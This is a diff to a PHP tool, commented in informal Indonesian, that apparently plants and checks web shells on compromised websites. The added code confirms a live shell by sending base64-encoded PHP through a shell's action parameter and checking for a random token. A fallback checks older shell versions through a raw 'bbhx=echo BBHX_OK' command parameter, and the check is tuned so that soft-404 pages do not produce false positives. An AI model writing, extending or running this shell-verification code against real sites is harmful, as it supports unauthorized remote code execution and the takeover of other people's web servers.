@@ -253,10 +253,36 @@ function save_state($base, array $s) {
     file_put_contents(state_file($base), json_encode($s, JSON_PRETTY_PRINT));
 }
 
+/**
+ * Probe verify shell v4: aksi `php` + marker acak yang GAK muncul di request (base64 doang).
+ * Halaman 404/soft-404 yang cuma mantulin URL/query (`?bbhx=echo BBHX_OK`) gak bisa lolos.
+ * Return ['url' => <url aksi php>, 'token' => <marker yang harus muncul di body>].
+ */
+function verify_shell_probe(Http $h, $url) {
+    $tok = 'BBHX_OK_' . bin2hex(random_bytes(5));
+    $code = 'echo ' . var_export($tok, true) . ';';
+    return [
+        'url'   => shell_url_action($url, 'php', ['c' => base64_encode($code)]),
+        'token' => $tok,
+    ];
+}
+
+/** Body balasan verify shell lama (v1/v2/v3, raw `echo BBHX_OK`): wajib output polos, bukan halaman HTML yang mantulin query. */
+function verify_shell_body_ok($body) {
+    $b = trim((string) $body);
+    if ($b === 'BBHX_OK') return true;
+    return strpos($b, 'BBHX_OK') === 0 && strlen($b) < 200 && !has($b, '<') && stripos($b, 'bbhx=') === false;
+}
+
 function verify_shell(Http $h, $url) {
     if (!$url) return false;
-    $r = $h->request($url . (has($url, '?') ? '&' : '?') . 'bbhx=' . urlencode('echo BBHX_OK'));
-    return $r['code'] === 200 && has($r['body'], 'BBHX_OK');
+    // 1) shell v4: aksi php + token acak (token gak ada di URL -> aman dari 404 page yang mantulin query)
+    $p = verify_shell_probe($h, $url);
+    $r = $h->request($p['url']);
+    if ($r['code'] === 200 && has($r['body'], $p['token'])) return true;
+    // 2) fallback shell lama: raw echo BBHX_OK, body wajib polos
+    $r2 = $h->request($url . (has($url, '?') ? '&' : '?') . 'bbhx=' . urlencode('echo BBHX_OK'));
+    return $r2['code'] === 200 && verify_shell_body_ok($r2['body']);
 }
 
 function get_rest_nonce(Http $h) {
